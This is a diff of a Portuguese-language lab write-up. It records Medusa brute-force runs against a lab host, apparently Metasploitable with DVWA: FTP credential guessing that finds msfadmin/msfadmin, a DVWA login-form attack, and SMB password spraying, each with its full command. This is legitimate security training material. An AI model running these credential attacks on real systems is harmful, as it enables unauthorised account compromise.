@@ -1,19 +1,19 @@
 
-### 2. Força Bruta em FTP (`-M ftp`)
+###  Força Bruta em FTP (`-M ftp`)
 
 ```bash
 medusa -h 192.168.56.102 -U users.txt -P pass.txt -M ftp -t 4
 ```
 * **Resultado:** Credencial válida identificada (`User: msfadmin` / `Password: msfadmin`), evidenciando o risco de contas padrão e palavras-passe iguais ao nome de utilizador.
 
-### 3. Automação em Formulário Web – DVWA (`-M http`)
+###  Automação em Formulário Web – DVWA (`-M http`)
 Com o DVWA configurado em nível de segurança **Low**:
 ```bash
 medusa -h 192.168.56.102 -U users.txt -P pass.txt -M http -m PAGE:'/dvwa/login.php' -m FORM:'username=^USER^&password=^PASS^&Login=Login' -m 'FAIL=Login failed' -t 4
 ```
 * **Análise:** A execução demonstrou a importância de configurar corretamente os parâmetros de validação de resposta do módulo HTTP do Medusa (`DIR`, `FORM`, `DENY`/`FAIL`), evitando falsos positivos quando o critério de falha não corresponde ao esperado pelo módulo.
 
-### 4. Password Spraying em SMB (`-M smbnt`)
+###  Password Spraying em SMB (`-M smbnt`)
 Teste de palavras-passe comuns contra a lista de utilizadores enumerados, reduzindo o risco de bloqueio imediato de contas:
 ```bash
 medusa -h 192.168.56.102 -U users.txt -p password -M smbnt -t 2
